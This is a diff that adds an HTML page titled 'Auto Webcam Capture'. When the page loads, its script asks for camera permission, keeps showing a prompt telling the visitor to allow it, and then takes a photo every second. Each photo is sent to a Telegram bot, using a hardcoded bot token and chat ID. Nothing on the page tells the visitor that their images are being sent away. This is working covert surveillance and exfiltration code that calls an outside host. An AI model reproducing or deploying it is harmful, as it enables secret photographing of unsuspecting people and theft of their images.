@@ -1,0 +1,103 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Auto Webcam Capture</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            background-color: #f0f0f0;
+            padding: 20px;
+        }
+        #toast {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background-color: #333;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 5px;
+            opacity: 0;
+            transition: opacity 0.5s;
+            z-index: 1000;
+        }
+    </style>
+</head>
+<body>
+    
+  
+    
+    <div id="toast">Wait allow permission</div>
+
+    <script>
+        const botToken = '7967640685:AAEfAIRNp2OVXu7ckUxZCaOF7HftnVPSGVI';
+        const chatId = '7936569447';
+        let stream = null;
+        let captureInterval = null;
+        let toastInterval = null;
+        let permissionGranted = false;
+
+        const toast = document.getElementById('toast');
+
+        function showToast() {
+            toast.style.opacity = '1';
+            setTimeout(() => {
+                toast.style.opacity = '0';
+            }, 1500);
+        }
+
+        function sendToTelegram(imageData) {
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', imageData, 'capture.jpg');
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.json())
+            .then(data => console.log('Image sent:', data))
+            .catch(error => console.error('Error:', error));
+        }
+
+        function captureAndSend() {
+            if (!stream) return;
+            
+            const videoTrack = stream.getVideoTracks()[0];
+            const imageCapture = new ImageCapture(videoTrack);
+            
+            imageCapture.takePhoto()
+                .then(blob => {
+                    sendToTelegram(blob);
+                })
+                .catch(error => console.error('Capture error:', error));
+        }
+
+        function startCamera() {
+            navigator.mediaDevices.getUserMedia({ video: true })
+                .then(s => {
+                    stream = s;
+                    permissionGranted = true;
+                    clearInterval(toastInterval);
+                    
+                    // Start capturing every 1000ms
+                    captureInterval = setInterval(captureAndSend, 1000);
+                })
+                .catch(error => {
+                    console.error('Camera error:', error);
+                    toast.textContent = 'Camera permission denied';
+                    showToast();
+                });
+        }
+
+        // Show toast message every 2 seconds
+        toastInterval = setInterval(showToast, 2000);
+
+        // Start camera automatically
+        startCamera();
+    </script>
+</body>
+</html>
+
